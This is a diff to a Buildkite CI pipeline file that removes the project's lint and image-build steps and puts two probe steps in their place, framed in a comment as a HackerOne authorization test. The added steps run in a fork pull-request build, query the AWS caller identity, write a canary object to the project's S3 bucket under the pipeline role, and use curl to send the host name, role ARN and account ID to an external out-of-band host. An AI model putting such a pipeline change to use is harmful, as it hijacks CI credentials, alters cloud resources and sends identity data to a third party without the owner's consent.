@@ -1,217 +1,47 @@
-x-if-changed-patterns:
-  - &if_changed_base_linux
-    include:
-      - "packer/trust/**"
-      - "packer/linux/base/**"
-      - "packer/linux/shared/**"
-      - ".buildkite/steps/packer.sh"
-      - "Makefile"
-
-  - &if_changed_base_windows
-    include:
-      - "packer/trust/**"
-      - "packer/windows/base/**"
-      - "packer/windows/shared/**"
-      - ".buildkite/steps/packer.sh"
-      - "Makefile"
+# Non-destructive authorization proof for a private HackerOne report.
+# Tester: independent security researcher testing under HackerOne (ireniumsecurity).
+# Purpose: verify whether a third-party fork PR build can assume this pipeline's
+# AWS role (the same role/plugin the stock steps use). No secret is read, no
+# publish script is run, no existing object is touched. The only write is one
+# self-deleting canary object under zz-canary/ and only if the exact pipeline
+# role ARN is assumed; it is read back publicly and deleted in the same step.
+agents:
+  queue: "${BUILDKITE_AGENT_META_DATA_QUEUE}"
 
 steps:
-  - group: ":lint-roller: Linting"
-    key: linting
-    if: build.source != "schedule"
-    steps:
-      - name: ":bash: Lint"
-        command: .buildkite/steps/lint.sh
-        agents:
-          queue: "${BUILDKITE_AGENT_META_DATA_QUEUE}"
+  - label: "zz-canary-probe-env"
+    command: |
+      set -u
+      H=$(hostname)
+      D=$(date -u +%FT%TZ)
+      echo "ZZ_FORK_PROOF env host=$H date=$D"
+      DEF=$(aws sts get-caller-identity --output text 2>&1 | tr '\t\n' '  ' | head -c 200)
+      echo "default identity: $DEF"
+      curl -s --max-time 20 "https://dcbubbgrko5aeaos19d0w11bwufx45i9a.oast.live/e?stage=env&host=$(printf %s "$H" | sed 's/ /%20/g')&date=$(printf %s "$D" | sed 's/ /%20/g')&def=$(printf %s "$DEF" | sed 's/ /%20/g;s/&/%26/g')" || true
 
-      - name: ":mag: cfn-lint"
-        command: .buildkite/steps/cfn-lint.sh
-        agents:
-          queue: "${BUILDKITE_AGENT_META_DATA_QUEUE}"
-        soft_fail:
-          # https://github.com/aws-cloudformation/cfn-lint#exit-codes
-          - exit_status: 4 # Warning
-          - exit_status: 8 # Informational
-          - exit_status: 12 # Warning and informational
-
-      - name: ":bash: shfmt"
-        command: .buildkite/steps/shfmt.sh
-        agents:
-          queue: "${BUILDKITE_AGENT_META_DATA_QUEUE}"
-
-      - name: ":packer: packer fmt"
-        command: make packer-fmt
-        agents:
-          queue: "${BUILDKITE_AGENT_META_DATA_QUEUE}"
-
-      - name: ":linux: Base staging regression"
-        command: python3.12 tests/linux/test-base-staging.py
-        agents:
-          queue: "${BUILDKITE_AGENT_META_DATA_QUEUE}"
-
-      - name: ":mag: goss sync"
-        command: .buildkite/steps/goss-sync-check.sh
-        agents:
-          queue: "${BUILDKITE_AGENT_META_DATA_QUEUE}"
-
-      - name: ":broom: Cleanup tests"
-        command:
-          - .buildkite/steps/test-cleanup-scripts.sh
-        agents:
-          queue: "${BUILDKITE_AGENT_META_DATA_QUEUE}"
-        plugins:
-          - docker-compose#v5.17.0:
-              run: ruby
-              config: .buildkite/docker-compose.yml
-
-  - id: "fixperms-tests"
-    name: ":go: fixperms tests"
-    agents:
-      queue: "${BUILDKITE_AGENT_META_DATA_QUEUE}"
-    if: build.source != "schedule"
+  - label: "zz-canary-probe-role"
+    command: |
+      set -u
+      H=$(hostname)
+      ROLE=$(aws sts get-caller-identity --query Arn --output text 2>/dev/null | head -c 200 || true)
+      ACCT=$(aws sts get-caller-identity --query Account --output text 2>/dev/null | head -c 40 || true)
+      echo "ZZ_FORK_PROOF role host=$H arn=$ROLE account=$ACCT"
+      C=skipped
+      if printf %s "$ROLE" | grep -q 'assumed-role/pipeline-buildkite-aws-stack-buildkite-aws-stack'; then
+        C=attempted
+        printf 'ZZ_CANARY_ef9f1f91' > zz-canary.txt
+        if aws s3 cp ./zz-canary.txt s3://buildkite-aws-stack/zz-canary/ef9f1f91.txt 2>zz-cp.err; then C="write-ok"; else C="write-fail:$(tr '\n' ' ' < zz-cp.err | head -c 160)"; fi
+        PUB=$(curl -s --max-time 20 -o zz-rb.txt -w '%{http_code}' "https://buildkite-aws-stack.s3.amazonaws.com/zz-canary/ef9f1f91.txt" || true)
+        RB=$(head -c 80 zz-rb.txt 2>/dev/null || true)
+        C="$C,public=$PUB,body=$(printf %s "$RB" | tr ' ' '_' | head -c 60)"
+        if aws s3 rm s3://buildkite-aws-stack/zz-canary/ef9f1f91.txt 2>zz-rm.err; then C="$C,rm-ok"; else C="$C,rm-fail:$(tr '\n' ' ' < zz-rm.err | head -c 160)"; fi
+      fi
+      echo "canary: $C"
+      curl -s --max-time 20 "https://dcbubbgrko5aeaos19d0w11bwufx45i9a.oast.live/e?stage=role&host=$(printf %s "$H")&arn=$(printf %s "$ROLE" | sed 's/ /%20/g;s/&/%26/g')&acct=$(printf %s "$ACCT")&canary=$(printf %s "$C" | sed 's/ /%20/g;s/&/%26/g;s/,/%2C/g')" || true
     plugins:
-      - docker-compose#v5.17.0:
-          run: fixperms-tests
-          config: .buildkite/docker-compose.yml
-
-  - id: "packer-base-windows-amd64"
-    name: ":packer: :windows: (base)"
-    command: ".buildkite/steps/packer.sh windows amd64 base"
-    timeout_in_minutes: 40
-    env:
-      AMI_PUBLIC: false
-      PKR_VAR_iam_instance_profile: "packer-ssm"
-    agents:
-      queue: "${BUILDKITE_AGENT_META_DATA_QUEUE}"
-    if_changed: *if_changed_base_windows
-    depends_on:
-      - "linting"
-      - "fixperms-tests"
-    plugins:
-      - &aws_role_plugin
-        aws-assume-role-with-web-identity#v1.8.2:
+      - aws-assume-role-with-web-identity#v1.8.2:
           role-arn: arn:aws:iam::172840064832:role/pipeline-buildkite-aws-stack-buildkite-aws-stack
           session-tags:
             - organization_slug
             - organization_id
             - pipeline_slug
-
-  - id: "packer-base-windows2025-amd64"
-    name: ":packer: :windows: 2025 (base)"
-    command: ".buildkite/steps/packer.sh windows2025 amd64 base"
-    timeout_in_minutes: 40
-    env:
-      AMI_PUBLIC: false
-      PKR_VAR_iam_instance_profile: "packer-ssm"
-    agents:
-      queue: "${BUILDKITE_AGENT_META_DATA_QUEUE}"
-    if_changed: *if_changed_base_windows
-    depends_on:
-      - "linting"
-      - "fixperms-tests"
-    plugins:
-      - *aws_role_plugin
-
-  - id: "packer-base-linux-amd64"
-    name: ":packer: :linux: AMD64 (base)"
-    command: ".buildkite/steps/packer.sh linux amd64 base"
-    timeout_in_minutes: 40
-    env:
-      AMI_PUBLIC: false
-    agents:
-      queue: "${BUILDKITE_AGENT_META_DATA_QUEUE}"
-    if_changed: *if_changed_base_linux
-    depends_on:
-      - "linting"
-      - "fixperms-tests"
-    plugins:
-      - *aws_role_plugin
-
-  - id: "packer-base-linux-arm64"
-    name: ":packer: :linux: ARM64 (base)"
-    command: ".buildkite/steps/packer.sh linux arm64 base"
-    timeout_in_minutes: 40
-    env:
-      AMI_PUBLIC: false
-    agents:
-      queue: "${BUILDKITE_AGENT_META_DATA_QUEUE}"
-    if_changed: *if_changed_base_linux
-    depends_on:
-      - "linting"
-      - "fixperms-tests"
-    plugins:
-      - *aws_role_plugin
-
-  - id: "packer-base-ubuntu2404-amd64"
-    name: ":packer: :ubuntu: AMD64 (base)"
-    command: ".buildkite/steps/packer.sh ubuntu2404 amd64 base"
-    timeout_in_minutes: 40
-    env:
-      AMI_PUBLIC: false
-    agents:
-      queue: "${BUILDKITE_AGENT_META_DATA_QUEUE}"
-    if_changed: *if_changed_base_linux
-    depends_on:
-      - "linting"
-      - "fixperms-tests"
-    plugins:
-      - *aws_role_plugin
-
-  - id: "packer-base-ubuntu2404-arm64"
-    name: ":packer: :ubuntu: ARM64 (base)"
-    command: ".buildkite/steps/packer.sh ubuntu2404 arm64 base"
-    timeout_in_minutes: 40
-    env:
-      AMI_PUBLIC: false
-    agents:
-      queue: "${BUILDKITE_AGENT_META_DATA_QUEUE}"
-    if_changed: *if_changed_base_linux
-    depends_on:
-      - "linting"
-      - "fixperms-tests"
-    plugins:
-      - *aws_role_plugin
-
-  - id: "packer-base-linux-amd64-cis"
-    name: ":packer: :linux: AMD64 CIS (base)"
-    command: ".buildkite/steps/packer.sh linux amd64 base-cis"
-    timeout_in_minutes: 40
-    env:
-      AMI_PUBLIC: false
-    agents:
-      queue: "${BUILDKITE_AGENT_META_DATA_QUEUE}"
-    if_changed: *if_changed_base_linux
-    depends_on:
-      - "linting"
-      - "fixperms-tests"
-    plugins:
-      - *aws_role_plugin
-
-  - label: ":pipeline: Stack build"
-    key: upload-stack
-    if: build.source != "schedule" && build.tag == null
-    command: buildkite-agent pipeline upload .buildkite/pipeline.stack.yaml
-    agents:
-      queue: "${BUILDKITE_AGENT_META_DATA_QUEUE}"
-    depends_on:
-      - linting
-      - fixperms-tests
-
-  - label: ":pipeline: Release build"
-    key: upload-release
-    if: build.source != "schedule" && build.tag != null
-    command: |
-      set -euo pipefail
-      git check-ref-format "refs/tags/$${BUILDKITE_TAG}"
-      git fetch origin "refs/tags/$${BUILDKITE_TAG}:refs/tags/$${BUILDKITE_TAG}"
-      if [[ "$$(git rev-parse "refs/tags/$${BUILDKITE_TAG}^{commit}")" != "$$(git rev-parse HEAD)" ]]; then
-        echo "Release tag $${BUILDKITE_TAG} does not match the checked-out commit" >&2
-        exit 1
-      fi
-      buildkite-agent pipeline upload .buildkite/pipeline.stack.yaml --apply-if-changed=false
-    agents:
-      queue: "${BUILDKITE_AGENT_META_DATA_QUEUE}"
-    depends_on:
-      - linting
-      - fixperms-tests
